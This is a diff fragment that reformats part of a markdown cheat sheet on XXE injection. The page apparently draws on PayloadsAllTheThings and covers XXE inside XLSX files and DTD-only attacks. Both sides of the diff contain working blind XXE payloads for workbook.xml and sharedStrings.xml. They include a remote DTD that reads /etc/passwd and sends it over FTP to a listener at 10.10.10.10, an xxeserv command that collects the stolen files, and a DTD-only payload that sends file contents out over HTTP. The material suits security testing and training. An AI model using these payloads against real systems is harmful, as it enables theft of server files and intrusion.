-https://infozip.sourceforge.net/Zip.html
-) and not
-7z u
-/
-7za u
-(
-https://p7zip.sourceforge.net/
-) or
-7zz
-(
-https://www.7-zip.org/
-) because they won't recompress it the same way and many Excel parsing libraries will fail to recognize it as a valid Excel file. A valid  magic byte signature with (
-file XXE.xlsx
-) will be shown as
-Microsoft Excel 2007+
-(with
-zip -u
-) and an invalid one will be shown as
-Microsoft OOXML
-. Alternatively, with 7z you can specify the correct compression algorithm with:
-7z a -tzip
-to get the correct signature.
+Warning: Use `zip -u` ([https://infozip.sourceforge.net/Zip.html](https://infozip.sourceforge.net/Zip.html)) and not `7z u` / `7za u` ([https://p7zip.sourceforge.net/](https://p7zip.sourceforge.net/)) or `7zz` ([https://www.7-zip.org/](https://www.7-zip.org/)) because they won't recompress it the same way and many Excel parsing libraries will fail to recognize it as a valid Excel file. A valid magic byte signature with (`file XXE.xlsx`) will be shown as `Microsoft Excel 2007+` (with `zip -u`) and an invalid one will be shown as `Microsoft OOXML`. Alternatively, with 7z you can specify the correct compression algorithm with: `7z a -tzip` to get the correct signature.
 
-Add your blind XXE payload inside
-xl/workbook.xml
-.
+Add your blind XXE payload inside `xl/workbook.xml`.
 
-html / xml
-4 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8" standalone="yes"?>
 <!DOCTYPE cdl [<!ELEMENT cdl ANY ><!ENTITY % asd SYSTEM "http://10.10.10.10:8000/xxe.dtd">%asd;%c;]>
 <cdl>&rrr;</cdl>
 <workbook xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships">
 ```
 
-Alternatively, add your payload in
-xl/sharedStrings.xml
-:
+Alternatively, add your payload in `xl/sharedStrings.xml`:
 
-html / xml
-3 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8" standalone="yes"?>
 <!DOCTYPE cdl [<!ELEMENT t ANY ><!ENTITY % asd SYSTEM "http://10.10.10.10:8000/xxe.dtd">%asd;%c;]>
 <sst xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main" count="10" uniqueCount="10"><si><t>&rrr;</t></si><si><t>testA2</t></si><si><t>testA3</t></si><si><t>testA4</t></si><si><t>testA5</t></si><si><t>testB1</t></si><si><t>testB2</t></si><si><t>testB3</t></si><si><t>testB4</t></si><si><t>testB5</t></si></sst>
 ```
 
-Using a remote DTD will save us the time to rebuild a document each time we want to retrieve a different file.
-Instead we build the document once and then change the DTD.
-And using FTP instead of HTTP allows to retrieve much larger files.
+Using a remote DTD will save us the time to rebuild a document each time we want to retrieve a different file. Instead we build the document once and then change the DTD. And using FTP instead of HTTP allows to retrieve much larger files.
 
-xxe.dtd
+`xxe.dtd`
 
-html / xml
-2 lines
-Copy
-
-```
+```html
 <!ENTITY % d SYSTEM "file:///etc/passwd">
 <!ENTITY % c "<!ENTITY rrr SYSTEM 'ftp://10.10.10.10:2121/%d;'>">
 ```
 
-Serve DTD and receive FTP payload using
-staaldraad/xxeserv
-:
+Serve DTD and receive FTP payload using [staaldraad/xxeserv](https://github.com/staaldraad/xxeserv):
 
-ps1
-Copy
-
-```
+```shell
 xxeserv -o files.log -p 2121 -w -wd public -wp 8000
 ```
 
-Sources:
+**Referensi:**
 - https://infozip.sourceforge.net/Zip.html
 - https://p7zip.sourceforge.net/
 - https://www.7-zip.org/
 - https://github.com/staaldraad/xxeserv
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xxe-inside-xlsx-file
 
-## XXE in Exotic Files > XXE Inside DTD file
+---
 
-Most XXE payloads detailed above require control over both the DTD or
-DOCTYPE
-block as well as the
-xml
-file.
-In rare situations, you may only control the DTD file and won't be able to modify the
-xml
-file. For example, a MITM.
-When all you control is the DTD file, and you do not control the
-xml
-file, XXE may still be possible with this payload.
+## 28. XXE in Exotic Files > XXE Inside DTD file
 
-html / xml
-6 lines
-Copy
+Most XXE payloads detailed above require control over both the DTD or `DOCTYPE` block as well as the `xml` file. In rare situations, you may only control the DTD file and won't be able to modify the `xml` file. For example, a MITM. When all you control is the DTD file, and you do not control the `xml` file, XXE may still be possible with this payload.
 
-```
+```html
 <!-- Load the contents of a sensitive file into a variable -->
 <!ENTITY % payload SYSTEM "file:///etc/passwd">
 <!-- Use that variable to construct an HTTP get request with the file contents in the URL -->
@@ -923,5 +746,5 @@ Copy
 %external;
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xxe-inside-dtd-file
